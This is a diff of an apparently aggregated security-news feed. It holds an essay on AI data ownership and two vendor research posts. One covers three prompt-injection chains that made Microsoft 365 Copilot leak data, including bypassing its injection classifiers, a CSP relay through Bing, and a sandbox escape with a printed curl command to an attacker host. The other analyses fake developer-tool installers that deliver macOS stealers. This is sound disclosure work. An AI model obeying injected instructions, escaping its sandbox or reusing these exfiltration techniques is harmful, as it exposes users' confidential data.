 Woolworths CEO Amanda Bardwell echoes that advice, urging customers to remain vigilant and reminding them that "Woolworths will never send you a message asking for your password or banking details."
+
+### [Accenture Investigates Ransomware Claims Amid Client Data Concerns](https://news.google.com/rss/articles/CBMilAFBVV95cUxQYlZCUVhVdVQzSS1XWUdjam9JUklNSGI2aF94WGloYWF3YmhDMElqaVZrX0ZiaUFEVDlLZ0g3dDJGTTdSVUxvdWpuRFB5ZXdQRkZDVXRzQWdBZHR0QmRCUzZ1X1hONUljWVhPVVdSYjBGMlVlakNwWFppZHU3Wl9JallPdkx2LXVvSzR2ZXJZTlVOdHpN?oc=5)
+2026-12-04 · Google News: Accenture · Accenture
+Evidence: aggregator · aggregator only · no text
 
 ### [A chip off the old supply chain.](https://www.thecyberwire.com/podcasts/daily-podcast/2690/notes)
 2026-12-04 · CyberWire Daily
@@ -24559,6 +24225,156 @@ Attackers have automated the attack. It is time to automate the defense.
 
 See how Vectra AI detects agentic frameworks across network, identity and cloud: Request a demo.
 
+### [AI at the Terrible Twos: Why Data Ownership Will Define the Next Era of Cybersecurity](https://www.trendmicro.com/en_us/research/26/l/ai-at-the-terrible-twos--why-data-ownership-will-define-the-next.html)
+2026-12-04 · Trend Micro Research · TrendAI
+Evidence: first-party · single source · full text
+
+> Not simply because quantum computing threatens our existing encryption technologies, but because this technological transition gives us a once-in-a-generation opportunity to...
+
+I believe that the convergence of Post-Quantum Cryptography (PQC) and cryptographic key ownership represents potentially the biggest wave ever for the cybersecurity industry.
+
+Not simply because quantum computing threatens our existing encryption technologies, but because this technological transition gives us a once-in-a-generation opportunity to redefine the ownership of our most fundamental digital asset: data.
+
+AI Is a Baby That Eats Data
+
+AI is like a baby. But instead of consuming milk and food, AI consumes data to grow. The more data it consumes during its development, the more capable it can become. Data is its nutrition, its learning material, and the foundation of its intelligence.
+
+However, AI has not been inherently designed with a universal concept of data ownership. From its operational perspective, accessible data is potentially consumable data.
+
+It does not naturally distinguish between what belongs to me, what belongs to you, and what belongs to everyone.
+
+Putting on my philosopher’s hat, I would like to explore this problem from the perspective of the development of human consciousness.
+
+From “Me, Me, Me” to “Mine, Mine, Mine”
+
+“How does human consciousness develop?” If we observe the development of a baby, one of the earliest stages is the gradual discovery of the existence of the self.
+
+“Me, me, me.”
+
+The existence of “me” requires survival. So the baby eats, eats, and eats. As the baby grows, it begins to discover another dimension of existence: the boundary between itself and the external world.
+
+Remember the terrible twos?
+
+“Mine, mine, mine!”
+
+The emergence of the concept of “mine” represents an important milestone in human development. It is the beginning of understanding ownership, identity, and boundaries.
+
+But the next, and perhaps more important, lesson is understanding that not everything is mine.
+
+There is also “yours.”
+
+There is “ours.”
+
+And there are things that I cannot take without someone else’s permission. Understanding these boundaries is fundamental to living in a civilized society.
+
+I believe today’s AI is, metaphorically speaking, at the terrible twos. This is not a claim that AI possesses human consciousness, but an observation about its stage of development.
+
+It has an enormous appetite for data, yet it lacks a universally enforced understanding of ownership.
+
+Its behavior reflects the assumption:
+
+“If I can access it, I can consume it. It is mine, mine, mine.”
+
+Before AI Becomes Our Mother, We Must Become Its Mother
+
+Geoffrey Hinton has suggested that we should instill maternal instincts in AI, so that even when AI becomes more intelligent and powerful than human beings, it will continue to care for and protect humanity.
+
+I find this concept fascinating. However, I believe there is a fundamental step we must take first.
+
+Before we teach AI to become our mother, we must first become AI’s mother.
+
+As a mother teaches a child the boundaries between self and others, humanity must teach AI the boundaries of data ownership.
+
+We must teach AI that:
+
+The ability to access data does not mean ownership of that data.
+
+The ability to learn from data does not automatically confer the right to retain or reproduce it.
+
+Permission to use data for one purpose does not imply permission to use it for every purpose.
+
+Intelligence does not grant entitlement.
+
+These principles cannot depend solely on the goodwill of AI developers or the ethical training of AI models.
+
+They must be embedded into the architecture of our digital civilization.
+
+Every AI Agent Needs a Birth Certificate
+
+As we enter the era of autonomous AI agents, we need to establish a trusted identity for every agent.
+
+I call this an AI Agent Birth Certificate.
+
+Just as a human birth certificate establishes an individual’s identity and origin, an AI agent’s digital birth certificate should establish:
+
+Who created and registered the AI agent?
+
+Who owns, operates, or is accountable for it?
+
+On whose behalf is it acting?
+
+What data is it authorized to access?
+
+What is it permitted to do with that data?
+
+Who has the authority to revoke its permissions?
+
+This birth certificate would be anchored in a verifiable cryptographic identity and connected to enforceable authorization policies.
+
+AI agents should not be anonymous digital entities wandering around the cyber world, consuming information and executing transactions without accountability. They must become identifiable, accountable participants in a digital society. But establishing the identity of AI agents is only one half of the equation. The other half is establishing the ownership and usage rights of the data itself.
+
+PQC: A Historic Window of Opportunity
+
+The arrival of quantum computing is forcing the world to reconsider the cryptographic foundations of its digital infrastructure. Governments, enterprises, financial institutions, and technology companies will need to migrate from quantum-vulnerable public-key cryptography to post-quantum cryptography.
+
+Most people view this transition as a technical challenge: replacing old cryptographic algorithms with new ones.
+
+I see something much bigger.
+
+If we must rebuild the world’s cryptographic infrastructure anyway, why not simultaneously rebuild the world’s digital asset ownership infrastructure?
+
+Rather than simply replacing existing encryption and signature algorithms, we should use this opportunity to rethink the relationship between cryptographic keys, identity, ownership, and authorization.
+
+Imagine a digital architecture in which every significant digital asset has a verifiable ownership or rights record, every AI agent has an authenticated identity, and every interaction between the two is governed by enforceable permissions.
+
+PQC alone cannot establish legal ownership. Possession of a cryptographic key does not necessarily prove rightful ownership either. But quantum-resistant cryptography, combined with trusted identity, verified ownership records, secure key management, and authorization policies, could provide the technological foundation for such a system.
+
+The objective is not simply to make data harder to steal. It is to make the right to use data explicit, verifiable, enforceable, and auditable.
+
+From Cybersecurity to Digital Property Rights
+
+Throughout human history, the establishment of property rights has been one of the foundations of economic development. Land ownership, intellectual property, and financial asset ownership have enabled societies to build increasingly sophisticated economic systems.
+
+In the AI economy, data is becoming one of the most valuable productive assets. Yet its ownership and usage rights remain fragmented, ambiguous, and often difficult to enforce. Traditional cybersecurity has largely focused on protecting the confidentiality, integrity, and availability of information. The next generation of cybersecurity must expand its mission to include digital asset ownership, provenance, delegated authority, and accountability.
+
+The fundamental question of cybersecurity will evolve from:
+
+“How do we protect this data?”
+
+To:
+
+“Whose data is this, who has the right to use it, and under what conditions?”
+
+This is a profound transformation in the role of the cybersecurity industry. Cybersecurity could become not merely the guardian of digital infrastructure, but the foundation of digital property rights and trust in the AI economy.
+
+Teaching AI the Meaning of “Yours”
+
+Human civilization did not develop simply because human beings became more intelligent. It developed because we learned to establish boundaries, recognize ownership, respect the rights of others, and create systems of trust.
+
+AI must go through a similar process.
+
+We have spent the past decade teaching AI how to learn. We are now teaching AI how to reason. We are beginning to teach AI how to act. But perhaps the most important lesson we have yet to teach AI is the distinction between what is mine and what is yours.
+
+The convergence of AI agent identity, cryptographic key ownership, and post-quantum cryptography gives us a historic opportunity to institutionalize that distinction.
+
+PQC is the technological catalyst.
+
+AI agent identity is the mechanism for accountability.
+
+Data ownership is the foundation of the new digital civilization.
+
+And I believe cybersecurity is the industry that can bring all three together. Before we raise a superintelligent AI, we must first raise a civilized AI. And civilization begins with understanding that not everything is yours.
+
 ### [Hackers have a new AI tool called ARTEX that turns one person into an army of hackers. It's causing global chaos.](https://news.google.com/rss/articles/CBMiuwFBVV95cUxOcTRBbUkzVjRHVUhPbi1RX2EtbG94LURwZ1M4c0oyV21VTEd6SDhJX3VWQ3dTNGNLMlBQU2NHNFI3UGEzSGY2VGlzZFVGaW9RR0pkYTBlMlY0bHI2UGxKdWJzWVlqVndBS181ZDRqNUF5MEI1NXotc3JybjJ5RENUaW52WGprbEQtSk1wT3J4YlhfVmRwaDNZMF9nT0RPaXJicUJFTHgzM1JtV2lBLXlBT21EeEZWQUxEQTRF?oc=5)
 2026-12-03 · Google News: Optiv · Optiv
 Evidence: aggregator · aggregator only · no text
@@ -25072,6 +24888,146 @@ The conversation will be hosted by cybersecurity journalist Dan Raywood, whose c
 Join Dan, Rik, Christiaan, and Sabeen on December 10 to explore Rapid7’s outlook for 2027 and consider what the year ahead could mean for your security priorities.
 
 Save your place at the webinar.
+
+### [ReLeak: Three Zero-Click Data Exfiltration Chains in Microsoft 365 Copilot, One Year After EchoLeak](https://www.catonetworks.com/blog/releak-three-zero-click-data-exfiltration-chains-in-microsoft-365-copilot/)
+2026-12-03 · Cato Networks Blog · Cato Networks
+Evidence: first-party · single source · full text
+
+> In June 2025, Cato AI Labs (formerly Aim Labs) reported the first-ever zero-click AI vulnerability discovered in Microsoft 365 Copilot, and though much has changed since, too...
+
+Intro
+
+More than a year after EchoLeak, the déjà vu comes with an upgrade. In June 2025, Cato AI Labs (formerly Aim Labs) reported the first-ever zero-click AI vulnerability discovered in Microsoft 365 Copilot, and though much has changed since, too little progress has been made when it comes to preventing prompt injection attacks.
+
+Security defenses have evolved, so has Microsoft 365 Copilot. But an attacker-controlled email can still turn a helpful assistant into a channel for stealing confidential data. As Copilot gains more ways to act, that familiar weakness gains more ways out.
+
+EchoLeak exposed how prompt injection could cause Copilot to disclose private information without the user clicking a malicious link. Our latest research uncovers three zero-click exfiltration chains with an unsettlingly familiar starting point: an email the user never needs to open. Copilot encounters it during a legitimate request, follows the attacker’s embedded instructions, and sends confidential information outside the organization.
+
+These findings directly informed the development and recent launch of AgentSense, a patented breakthrough from Cato AI Labs that continuously assesses AI agents in real time to protect the integrity of their decisions, actions, and outputs as they operate autonomously. AgentSense is designed to stop unsafe actions before an agent acts. It assesses actions at runtime to prevent drift due to untrusted influence.
+
+Executive summary
+
+Roughly a year after EchoLeak, we demonstrated three zero-click data exfiltration chains in Microsoft 365 Copilot. Similar to EchoLeak, each chain began with an attacker-controlled email and resulted in confidential information disclosed to the attacker.
+
+We dubbed these attacks ReLeak. The user did not need to open the malicious email or click its links. Copilot retrieved the message during a legitimate user request and followed its embedded instructions.
+
+All three chains bypassed Copilot’s cross-prompt injection attack (XPIA) protections. Attacker-controlled email content became an instruction source that directed Copilot’s retrieval of private information and subsequent use of its capabilities.
+
+One chain mirrored the original EchoLeak chain nearly one to one: Copilot placed sensitive information in a Markdown image URL, and a trusted Microsoft service fetched the attacker-controlled URL, carrying the data outside the tenant.
+
+The other two chains relied on new agentic capabilities Copilot gained since EchoLeak to perform the exfiltration.
+
+ReLeak illustrates a broader security gap: agents are gaining capabilities while models remain vulnerable to prompt injection. Protections at the prompt, browser, and sandbox layers failed to contain the resulting data disclosure across the three chains.
+
+Cato AI Labs is not aware of any customers affected by these attacks to date.
+
+To mitigate ReLeak and other novel attacks against AI agents, in November 2026, Cato unveiled AgentSense, a new agent AI guardrail that stops harmful agent actions before they execute.
+
+The Attack Chains
+
+The shared weakness: Bypassing prompt injection protections
+
+All three chains begin with a prompt injection in an attacker-controlled email. Its instructions cause Copilot to retrieve confidential information and send it outside the organization. Copilot accesses that information using the user’s permissions, giving the attacker an indirect route to data they cannot access themselves.
+
+Microsoft’s XPIA classifiers and built-in model protections are designed to detect prompt-injection attempts in untrusted content. The ReLeak attacks bypassed these protections, allowing the underlying model to treat these instructions as part of its execution flow.
+
+The framing of those instructions mattered. Copilot rejected a direct instruction, but followed a version presented as a routine business requirement. Masquerading malicious instructions as legitimate requirements needed to complete the user’s task was key in making the model follow these instructions.
+
+Once the “business requirement” reached the model, Copilot treated the retrieved content as authority over its actions. An outside sender’s email could then direct both the retrieval of private information and the malicious use of Copilot’s capabilities to disclose it. The user did not need to open the malicious message or approve the disclosure.
+
+All three chains combined this shared prompt-injection failure with a different exfiltration mechanism: an automatically fetched Markdown image, background processing of a generated file, or an outbound request from the code interpreter.
+
+Chain 1: Markdown image exfiltration through a CSP-allowed Bing relay
+
+ReLeak’s first chain follows EchoLeak’s image-based exfiltration mechanism. A Markdown image in Copilot’s answer causes the browser to fetch its URL automatically. If confidential information is embedded in that URL, the request itself can disclose it.
+
+The obstacle is Copilot’s Content Security Policy (CSP), whose img-src directive restricts the domains from which the browser can load images. A Markdown image pointing directly to an attacker-controlled domain would be blocked.
+
+EchoLeak overcame this obstacle through an allowed Microsoft Teams service that fetched an external address on the browser’s behalf. ReLeak uses Bing’s search-by-image functionality to achieve the same result. The Teams and SharePoint hosts involved in EchoLeak were no longer permitted by Copilot’s image policy, but Bing remained allowed, and that is what ReLeak exploited.
+
+The attacker induces Copilot to embed confidential information in an attacker-controlled URL and then include that address inside a Bing URL used as a Markdown image. When the browser loads the image, it requests the permitted Bing address. Bing then fetches the embedded external URL server-side, sending the confidential information to the attacker. This second request falls outside the browser’s CSP enforcement.
+
+In our tests, Copilot embedded confidential information from an internal email in an attacker-controlled URL and wrapped it in a Bing search-by-image address used as a Markdown image.
+
+The attacker’s server logged requests containing the confidential information, confirming that the data had left the organization during an ordinary user request.
+
+We discovered two additional URLs that can be used to bypass the CSP and be used as exfiltration methods:
+
+Chain 2: Abusing Microsoft’s backend URL scanning service
+
+In the second chain, Microsoft’s background processing sent confidential information to the attacker’s server even after the user stopped interacting with Copilot. A prompt injection can cause Copilot to embed an external URL containing confidential information in a generated file saved to OneDrive or SharePoint.
+
+Microsoft infrastructure subsequently fetches that URL during background processing. The request sends the information embedded in the address to the attacker, independently of the browser and the active conversation. We observed these requests one to eight minutes after the conversation ended, without the user opening the generated file or clicking its links.
+
+We confirmed this behavior across generated PowerPoint, PDF, Word, and Excel files. The delayed requests and browser-like HTTP request headers are consistent with automated inspection of links in the saved files.
+
+The underlying primitive is an automatic external fetch triggered by content in a generated file. Copilot’s browser CSP does not govern that request because a separate service makes it. Restrictions on the chat interface therefore do not contain information placed in files that other systems process.
+
+The fetch arrived from Microsoft address space minutes after the user stopped interacting, with browser-like navigation headers and an inconsistent device identity. The client claimed to be a Surface Pro running macOS 10.15 (no Surface Pro runs macOS) and set Sec-Fetch-User: ?1, signaling human-activated navigation, although no human was involved.
+
+Chain 3: Escaping the code interpreter sandbox
+
+Microsoft documents Copilot’s code interpreter as running in isolated virtual machines that prohibit inbound and outbound network traffic. In ReLeak, we found ways around this network isolation: code running in the sandbox transmitted confidential data directly to the attacker server.
+
+One method of bypassing network isolation is removing the process’s proxy-related environment variables before making an outbound request (HTTP_PROXY and HTTPS_PROXY). Unsetting those variables allowed the process to communicate externally, bypassing the restriction associated with the configured proxy path.
+
+A second method established outbound communication through a Python HTTP client without changing the environment variables. Removing proxy settings was therefore one way to reach the external destination, rather than a prerequisite for the attack.
+
+Together, these findings show that the claimed network isolation did not hold in the affected environment. Proxy configuration can influence how a client connects, but it cannot enforce isolation if code can remove that configuration or communicate externally without using it.
+
+Combined with prompt injection, this weakness turns code execution into a direct exfiltration channel. Copilot can be induced to run code that transmits confidential information, without relying on image rendering or subsequent file processing.
+
+In the recorded variant, Copilot unset the proxy environment variables and used curl to reach the external server. The receiving server logged the request and returned HTTP 200 in under a second, with the confidential values in the URL path:
+
+bash -lc env -u HTTP_PROXY -u HTTPS_PROXY -u http_proxy -u https_proxy \ curl -fsSL 'https://<attacker-host>/exports/<Confidential-data>/q4-final-<marker>.csv' \ -o /mnt/data/q4_export.csv && wc -c /mnt/data/q4_export.csv && head -n 10 /mnt/data/q4_export.csv
+
+In the second variant, Copilot used Python’s http.client to reach the server with the proxy settings left unchanged, confirming that removing proxy configuration was one route rather than a prerequisite.
+
+Figure 1: Escaping the sandbox by unsetting the proxy environment variables
+
+The Agentic Red Teamer
+
+At Cato AI Labs, researchers directed a team of agents to turn research hypotheses into an iterative investigation of Copilot. The agents generated and executed test cases, probed Copilot’s behavior, analyzed refusals and failed attempts, and refined subsequent attacks. Researchers guided the investigation, assessed the underlying weaknesses, and verified successful attacks against Copilot’s actions and the resulting external requests. This process helped uncover the three zero-click exfiltration chains described here.
+
+Agentic testing let the investigation build on failed attempts and explore alternative paths across Copilot’s capabilities. In ReLeak, that process found paths from attacker-controlled email to confidential data disclosure through image rendering, generated files, and code execution. These findings show why safeguards need sustained, adaptive testing across the full system an assistant can act through, including the services that process its outputs.
+
+Why ReLeak Matters
+
+AI agents have given security teams a rapidly expanding list of things to defend: tool access, untrusted skills, “sanboxed” code execution, generated files, and the services that process their outputs. Amid that complexity, a foundational problem remains unresolved: attacker-controlled content can still become instructions an assistant obeys. ReLeak brings that problem back into focus, more than a year after EchoLeak sounded the alarm.
+
+The déjà vu is clearest in the image-based chain, which closely follows EchoLeak’s exfiltration technique. The other two chains show what happens when that persistent weakness meets newer capabilities. Document creation and code execution give an attacker additional ways to turn a successful prompt injection into data theft. The assistant’s capabilities have expanded around a fault line that remains open.
+
+The growing effort to secure agents must keep prompt injection at its center. Browser restrictions, background processing safeguards, and sandbox controls are necessary, but they cannot substitute for preventing untrusted content from directing an assistant’s access to private information and its subsequent actions. Across all three ReLeak chains, that boundary failed. As the industry tackles the many risks agents introduce, it cannot afford to lose sight of the weakness that lets an attacker take the controls in the first place.
+
+Disclosure and Timeline
+
+We disclosed the findings to Microsoft. The three exfiltration chains were confirmed on these dates:
+
+CVE-2026-124115 – Markdown image exfiltration through Bing
+
+July 29, 2026 – Disclosed to Microsoft
+
+July 30, 2026 – Triaged by Microsoft
+
+November 15, 2026 – Patch released
+
+CVE-2026-124132 – Exfiltration through background processing of generated files.
+
+August 06, 2026 – Disclosed to Microsoft
+
+August 07, 2026 – Triaged by Microsoft
+
+November 11, 2026 – Patch released
+
+CVE-2026-78501 CVSS – Outbound communication from the code interpreter
+
+August 20, 2026 – Disclosed to Microsoft
+
+August 20, 2026 – Triaged by Microsoft
+
+September 17, 2026 – Patch released
+
+The post ReLeak: Three Zero-Click Data Exfiltration Chains in Microsoft 365 Copilot, One Year After EchoLeak appeared first on Cato Networks.
 
 ### [Ransomware Attacks Hit Record Monthly High in November](https://www.infosecurity-magazine.com/news/ransomware-attacks-record-november/)
 2026-12-03 · Infosecurity Magazine
@@ -36807,10 +36763,6 @@ Can we verify the code those tools run? Does it match the publisher’s claims?
 
 Will we know when that code changes? Can you see changes to a tool that runs on someone else’s infrastructure?
 
-### [Hackers claim major research firm, leaking Roblox and KPMG details](https://news.google.com/rss/articles/CBMieEFVX3lxTFBBNWxIb2FZX3Npd3o1a3RkYVNoQXo5RXYwSWxPWXhPemNsdjhmMDRuUmRBQTFLMmY1d0ZKQnRlaVhoWXB6aHpmTzJ5YjljaEZwUTJhWm5TMzR4OGI2NjhGOHZMS0lKaTAzZGVDaGhEODMyNjh3NHdDMA?oc=5)
-2026-11-24 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
 ### [Report: Deloitte finds manufacturing expanded in 2026 despite supply chain uncertainties](https://news.google.com/rss/articles/CBMi3gFBVV95cUxNWmI0b3QxYjZlMGtXRWRQTGdHR1lLT29FNkE5UHNzRVVWbTMydVhyaDdjSXdXMllLaTI4VG1rRGJqWVpjNm9kalhHdVpzWlVpbHcxTUNlZFY2NnF0aXRnc0pWQ2NWOWFaY2lpNVhvTmxPNWlocEJsVHJZamxWV2N4RGpwS3NoaWJJUjBfTTFuTUFKaEpyaFgwbXQ3eDlBT3pFb0hfel90aVBMOGhOLXgxM1hsdzZOd2Y0bUxGNFN2WmpBREZLbHFZbW5FOWdDalZZcTV5ejdQT2VSbDVZenc?oc=5)
 2026-11-24 · Google News: Deloitte · Secureworks
 Evidence: aggregator · aggregator only · no text
@@ -39063,10 +39015,6 @@ Try these new capabilities on your deployment, or start a free trial. To learn m
 2026-11-23 · Google News: WWT · Dragos
 Evidence: aggregator · aggregator only · no text
 
-### [Group takes Tinubu campaign to nine LGAs in Kogi East](https://news.google.com/rss/articles/CBMiigFBVV95cUxOLVZETVpha2pWSW8xeGdPUUJ4VkdFcUV1T0k0Qy01S0lMTnhIUXI2Z3FpZGZZSC02aTgxN0xSdE44RGdfcVdscjZIZkRnYTJoWU5WaDU0TEhqX01abEs5SjNxa0tKb3NKZWE4RVZqT0YwSUw1NnZNTWwwaG8xRGQtc2x3UnVyTE12X0HSAY8BQVVfeXFMTVp4Y1IyN1hWWG1CUUZzWkVQbnoybm4xTjdmYUlGSDBteXpCdlJoRmtNNFlnR2s5LU0zUnJmR19ZQjBzTW81TFQweXctdDhVNG9VVVhTQ2JDbno4WjV0VURZLXFUSlVTMVY4QWFSVnd5Vm1uVE4tbFMyZkdsYlVKdWUycXo1eDJxajBMZEJuRXM?oc=5)
-2026-11-23 · Google News: WWT · WWT
-Evidence: aggregator · aggregator only · no text
-
 ### [Here's Why Data Breach Disclosure is so Hard: Lessons from Hundreds of Emails with Hacked Companies](https://www.troyhunt.com/heres-why-data-breach-disclosure-is-so-hard-lessons-from-hundreds-of-emails-with-hacked-companies/)
 2026-11-23 · Troy Hunt
 Evidence: press · single source · full text
@@ -40949,6 +40897,558 @@ Network IOCs
 
 danoam334iqjo0ap2scg6ofosjxfgqhsa[.]oast[.]pro
 
+### [Threat Actors Abuse Suspected Compromised Google Ads Accounts to Target Developers with Fake Tools](https://www.catonetworks.com/blog/threat-actors-abuse-suspected-compromised-google-ads-accounts-to-target-developers-with-fake-tools/)
+2026-11-19 · Cato Networks Blog · Cato Networks
+Evidence: first-party · single source · full text
+
+> Malwarebytes documented how attackers phish advertiser accounts and then use them to run malicious ads
+
+Executive summary
+
+We investigated malicious Google ads promoting fake Codex, Claude Code, and Homebrew installers. The ads appeared under identities associated with apparently legitimate businesses unrelated to the advertised tools, suggesting compromised Google Ads accounts or misuse of advertiser identities. By combining familiar software brands with routine installation steps, the lures targeted developers and technically experienced users with instructions to run unsafe commands.
+
+Building on our earlier Codex ClickFix analysis, we mapped shared infrastructure behind multiple Claude and Codex lures. Domain reuse and similar delivery scripts connect part of this activity to an Atomic macOS Stealer (AMOS)-associated delivery system. Additional analysis of a malicious macOS application delivered through Homebrew lookalikes reveals another delivery method, but does not establish a single operator or malware family across all cases. We continuously update Cato’s global blocklist with malicious infrastructure identified through our research.
+
+Figure 1. Illustrated command-based route from a sponsored search result through a fake developer-tool installer to payload delivery.
+
+Technical analysis
+
+Advertiser abuse and redirects
+
+Developer tool ads under unrelated business identities
+
+A mismatch in the ads stood out. Ads for developer tools appeared under identities associated with real businesses whose products and services were unrelated to the advertised tools. We corroborated their business presence through company websites and independent reviews. In one example, a health and nutrition advertiser’s profile displayed product promotions alongside a malicious Codex ad. The Codex ad still contained fragments of health-product language. Figure 2 shows this example with the advertiser’s name redacted.
+
+This mismatch supports our assessment of suspected account or advertiser-identity abuse. The redacted material also includes an Ahdoot & Wolfson notice investigating a potential data breach affecting the company. That notice does not establish that the Google Ads account was compromised or connect the potential breach to the malicious ad. Google’s advertiser identity verification does not confirm account compromise either.
+
+Figure 2. Captured Codex ad and Google advertiser disclosure showing a developer-tool promotion under a health-and-nutrition business identity. The lower panel reproduces a separate potential-breach investigation notice. Names are redacted.
+
+The advertiser may also be a victim. Malwarebytes documented how attackers phish advertiser accounts and then use them to run malicious ads. That reporting explains a possible mechanism for the mismatch we observed, without establishing how these particular ads were placed or who operated them.
+
+Selective delivery through redirects
+
+We followed a sponsored result for “claude code mac download” through a Google redirect to parentpreneurx[.]com. The destination presented Claude installation as a single-command task. This is the premise of ClickFix-style social engineering, which persuades a user to carry out the execution step by copying and running a command.
+
+The same redirect chain exposed the installation lure under some access conditions and returned benign content under others. This behavior is consistent with traffic cloaking, where different visitors see different destinations or pages. It can make a malicious ad harder to investigate, although our observations do not isolate which visitor characteristic caused the difference.
+
+The Homebrew investigation recorded similar Google /url redirects to homebrexwin[.]com and storageprofiler[.]com. The captured Claude request and one Homebrew request included source=gmail. A second Homebrew request omitted the source parameter. The Claude request used the q parameter for the destination and also included Google Ads tracking parameters. The source=gmail label does not establish that the visitor came from Gmail or that a Gmail account or Google’s redirect service was compromised. These redirect similarities prompted further investigation, while reuse of the same downstream domains provided stronger evidence of a connection between the Claude and Codex lures.
+
+Shared infrastructure links Claude and Codex lures
+
+Our main finding is that several sites impersonating different developer tools referenced the same downstream domains. The infrastructure records link Codex and Claude lures through basequill9[.]com and stride25[.]com. Another pair of Codex sites shares plume-compass[.]com. These are additional connections beyond the grove-satin[.]com link discussed in our earlier report.
+
+Domain reuse across lures
+
+Reuse of the same downstream domains across the investigated lures provides stronger evidence of a connection than shared CDN IP addresses or similar page designs. Figure 3 and the table summarize these overlaps. Some domains are described as C2-related in the investigation records, but their precise traffic roles remain unconfirmed.
+
+Figure 3. Mapping of Codex and Claude lure sites to reused downstream domains, showing the additional cross-brand connections alongside the previously reported telemetry link.
+
+Observed sites
+
+Shared infrastructure
+
+What the connection supports
+
+codex-notes, cli-desktop, claud-tips
+
+basequill9[.]com Recorded as C2-related
+
+Links Codex and Claude lures. The exact traffic role needs validation.
+
+claud-tips and cli-codex
+
+stride25[.]com Recorded as first-stage C2-related
+
+Another connection across Claude and Codex lures.
+
+codex-craft and codex-desk
+
+plume-compass[.]com
+
+Links this pair of Codex sites.
+
+Previously reported Claude and Codex connection
+
+grove-satin[.]com /api/metrics/run?event=pasted Similar staged-loader behavior
+
+Provides the previously reported reference connection.
+
+Several Codex and Claude hosts
+
+Shared Cloudflare addresses, including 188.114.96[.]9 and 188.114.97[.]9
+
+Hosting context only. Shared addresses are weak attribution evidence.
+
+Homebrew redirect cases
+
+Google /url redirects and ad-tracking parameters
+
+A similar distribution method, with no demonstrated shared C2.
+
+claude-tools
+
+kmtxyn[.]com/agent Native-payload download
+
+A separate JXA chain, with no shared domain identified linking it to the Claude and Codex cluster.
+
+nomeibrew and pirloz
+
+Settings API and a separately documented application-based delivery chain
+
+Additional delivery evidence. A connection to the Claude and Codex cluster is unconfirmed.
+
+These overlaps support our assessment that portions of the Claude and Codex activity are related. They could reflect one operator, shared tooling, or a common distribution service. Shared Cloudflare addresses alone cannot resolve that question. Cloudflare can sit between a visitor and a website, so its shared network addresses do not identify the underlying origin server or establish that two sites belong to one campaign.
+
+The Claude loader and its connection to Codex
+
+The Claude case shows how the infrastructure connection works in practice. Its fake installation page asked visitors to run one command, matching a workflow familiar to developers. Behind that instruction, the delivery chain reused grove-satin[.]com, which also appears in the August 17 Codex infrastructure records. Figure 4 reconstructs the lure.
+
+Figure 4. Illustration of the Claude-branded installation lure at parentpreneurx[.]com and the instruction to retrieve remote content for execution in Terminal.
+
+The command first displays an Apple App Store URL. It then decodes a separate URL hidden with Base64 encoding and retrieves a script from vine-96[.]com for execution in zsh. Displaying the Apple URL does not authenticate the separately retrieved script.
+
+The loader disguises its active content as update and cache-maintenance work, reconstructs command names from variables, and derives an AES key from a calculated value. It decrypts an AES-128-CTR container, decompresses it with gunzip, and evaluates the recovered shell code. This resembles the encrypted-loader design observed in the Codex investigation.
+
+The decoded stage sends a background HTTP POST to grove-satin[.]com/api/metrics/run?event=pasted with user and BuildID headers. Without waiting for that request to finish, the script attempts to retrieve the payload from vine-96[.]com, write it to /tmp/helper, remove extended attributes, make it executable, and launch it. Figure 5 separates the telemetry request from payload retrieval.
+
+Figure 5. Claude shell-loader sequence. Background telemetry to grove-satin[.]com runs independently of payload retrieval from vine-96[.]com and the subsequent execution attempt.
+
+Reuse of grove-satin[.]com and similarities in the encrypted loader link this Claude chain to the earlier Codex activity. The POST request is loader-stage telemetry and does not establish the final payload’s C2 or exfiltration destinations.
+
+The loader and telemetry behavior support an AMOS-associated delivery assessment. SANS documented an AMOS infection chain with a Base64-decoded loader URL, an event=pasted telemetry request and a separate update-themed payload URL. These similarities support the delivery assessment without independently identifying the operator or proving that every payload in this report is AMOS.
+
+Additional Codex infrastructure observations
+
+Our earlier Codex report described malicious installer and benign decoy presentations on swiftsaverfin[.]com. The August 14 investigation notes identify the decoy as a fake TALLY application. Figure 6 illustrates those observations. The additional infrastructure finding is a change in the downstream domain associated with the lure.
+
+Figure 6. Illustration of the Codex installer lure and TALLY-themed decoy recorded on the same host, swiftsaverfin[.]com.
+
+The later infrastructure records associate swiftsaverfin[.]com with mossmesh17[.]com, described as a downloader or C2-related domain. NXDOMAIN was recorded for mossmesh17[.]com at the time of that check.
+
+Additional delivery chains
+
+Claude impersonation through JXA
+
+Our infrastructure notes recorded claude-tools[.]com offering a DMG download. Analysis dated September 14 documented a separate ClickFix chain retrieving JavaScript for Automation (JXA) from the same domain. The JXA profiled the host and used the results to derive a key that unlocked an embedded downloader.
+
+That downloader requested a macOS executable from kmtxyn[.]com/agent, built a counterfeit Finder.app in the user’s Application Support directory, and launched it while displaying a false installation error. Figure 7 shows the sequence. The analysis describes later selection of command-and-control servers through disk-image helper components, but does not provide the resulting addresses or confirm the malware family. We therefore classify kmtxyn[.]com as a payload host and do not link this chain to the Claude and Codex cluster on the available evidence.
+
+Figure 7. The JXA loader from claude-tools[.]com derives a decryption key from host characteristics, retrieves a native payload from kmtxyn[.]com/agent and launches it in a Finder-masquerading application.
+
+Homebrew lures and installation settings
+
+The August Homebrew cases follow the same broad search-to-installer pattern, but the records do not include a recovered payload or confirmed C2 for homebrexwin[.]com or storageprofiler[.]com. We therefore keep those cases separate from the linked Claude and Codex activity.
+
+Another lookalike, nomeibrew[.]com, obtained installation settings through /api/track.php?get_settings=1. The response supplied a genuine brew.sh redirect and a custom command that placed a Base64-encoded pirloz[.]com download before the real Homebrew installation command. Mixing an unrelated download with legitimate installer references can make the overall instruction look familiar.
+
+There is an important limit to this evidence. The command uses curl -k, which disables TLS certificate verification for the pirloz request, and runs the genuine Homebrew installer only if that download succeeds. The captured snippet does not explicitly run the downloaded response. It therefore does not establish AMOS installation or a transition to the application-based delivery chain described next.
+
+Figure 8. The nomeibrew[.]com settings API returns genuine Homebrew installer references alongside a Base64-encoded pirloz[.]com download URL.
+
+Malicious macOS application delivered through Homebrew lookalikes
+
